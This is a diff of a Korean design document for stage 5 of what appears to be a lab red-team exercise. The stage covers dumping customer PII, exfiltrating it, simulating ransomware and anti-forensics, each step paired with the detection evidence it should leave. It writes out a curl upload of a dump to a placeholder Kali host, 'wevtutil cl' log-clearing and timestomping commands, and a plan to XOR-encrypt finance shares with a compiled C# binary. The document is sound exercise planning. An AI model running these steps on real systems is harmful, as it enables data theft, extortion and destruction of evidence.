@@ -1,6 +1,6 @@
 # 5단계 — 고객정보 유출 · 랜섬웨어 모사 · 안티포렌식 (③)
 
-> **담당:** R-ATK · **코드:** [`skylogis-killchain/stage5-exfil-skylock/`](https://github.com/skylogis-project/skylogis-killchain/tree/main/stage5-exfil-skylock) (`01-exfil-receiver.py`, `02-exfil-commands.sh`, `03-skylock-ransom-sim.ps1`, `04-antiforensics-sim.ps1`, `05-restore-extensions.ps1`) · **근거:** `project-plan.md` §3 · **상태:** 설계 확정 (기준일 2026-12-07)
+> **담당:** R-ATK · **코드:** [`skylogis-killchain/stage5-exfil-skylock/`](https://github.com/skylogis-project/skylogis-killchain/tree/main/stage5-exfil-skylock) (`01-exfil-receiver.py`, `02-exfil-commands.sh`, `skylock.cs`, `05-restore-extensions.ps1`) · **근거:** `project-plan.md` §3 · **상태:** 설계 확정, A5-06/07 생략 결정 (기준일 2026-12-10)
 > **ATT&CK:** T1005, T1213, T1560.001, T1048, T1041, T1486(모사), T1070.001, T1070.006
 
 ## 1. 목표와 성공 조건
@@ -9,8 +9,8 @@
 | --- | --- | --- |
 | 5-① | 고객 개인정보 덤프 | `shipment_recipients` 5,000행 덤프 |
 | 5-② | 외부 유출 | 덤프 파일을 `SKY-DC01`에서 `curl`로 Kali 수신 서버에 HTTP 전송 (D-40) |
-| 5-③ | 랜섬웨어 모사 | 더미 결산 폴더 파일 확장자 `.SKYLOCK`로 대량 변경 + 랜섬노트 텍스트 1개 (**암호화 없음**) |
-| 5-④ | 안티포렌식 | `wevtutil cl`로 이벤트 로그 삭제, `$MFT` 타임스톰핑 1건 이상 |
+| 5-③ | 랜섬웨어 모사 | C# SKYLOCK exe(`skylock.cs`)로 XOR 가역 암호화(키 `0x5B`, D-56) + `.SKYLOCK` 확장자 + 랜섬노트. 대상: `SKY-PC01` 로컬 결산 폴더 + `\\SKY-FS01\Finance` |
+| 5-④ | ~~안티포렌식~~ | **생략** — 포렌식 증거 최대 보존을 위해 이벤트 로그 삭제(A5-06)·타임스톰핑(A5-07) 미실행 |
 
 ## 2. 전제 조건
 
@@ -51,9 +51,9 @@ sequenceDiagram
 | A5-02 | `SELECT * FROM shipment_recipients;` (또는 `mysqldump skylogis_db shipment_recipients`) | `SKY-DC01`에서 `backup_admin`으로 `SKY-DB01:3306` 접속 (D-39) | `general.log` 대량 SELECT, 출발 IP `10.20.30.10` |
 | A5-03 | 덤프 압축 (`zip`/`tar`) | 출발 호스트 | T1560.001 |
 | A5-04 | `curl -X POST -F "file=@dump.zip" http://<Kali_IP>:<PORT>/upload` (D-40) | `SKY-DC01`(`10.20.30.10`) → `SKY-FW01` WAN → Kali | Suricata `DC` 대용량 HTTP 세션, filterlog 외부 전송, Sysmon 1 `curl.exe` |
-| A5-05 | `.SKYLOCK` 확장자 변경 스크립트 실행 + `README_SKYLOCK.txt` | `SKY-PC01` (및 공유 폴더) | Sysmon 11 대량 |
-| A5-06 | `wevtutil cl Security` / `System` / `Microsoft-Windows-Sysmon/Operational` | `SKY-PC01`, `SKY-DC01` | 1102, 104 — **Wazuh에는 이미 전송된 사본이 남음** |
-| A5-07 | 타임스톰핑 (`$STANDARD_INFORMATION` 시각 변경, 예: PowerShell `(Get-Item f).CreationTime = …`) | `SKY-PC01` | `$MFT` SI↔FN 불일치 |
+| A5-05 | C# SKYLOCK exe 실행: XOR `0x5B` 암호화 + `.SKYLOCK` 확장자 + `README_SKYLOCK.txt` 드롭. PtH cmd에서 `skylock.cs`를 C2→타겟 전송 후 `csc.exe` 컴파일·실행 | `SKY-PC01` 로컬 + `\\10.20.30.40\Finance` | Sysmon 1 (`csc.exe`, `skylock.exe`), Sysmon 11 대량, FIM |
+| A5-06 | ~~`wevtutil cl`~~ | **생략** — 포렌식 증거 보존 | — |
+| A5-07 | ~~타임스톰핑~~ | **생략** — 포렌식 증거 보존 | — |
 | A5-08 | (선택) 웹 EC2 로그 삭제 시도 `rm /var/log/skylogis/app.log` | 웹 EC2 | auditd `skylogis_log_tamper` |
 
 ## 4. 남는 증거
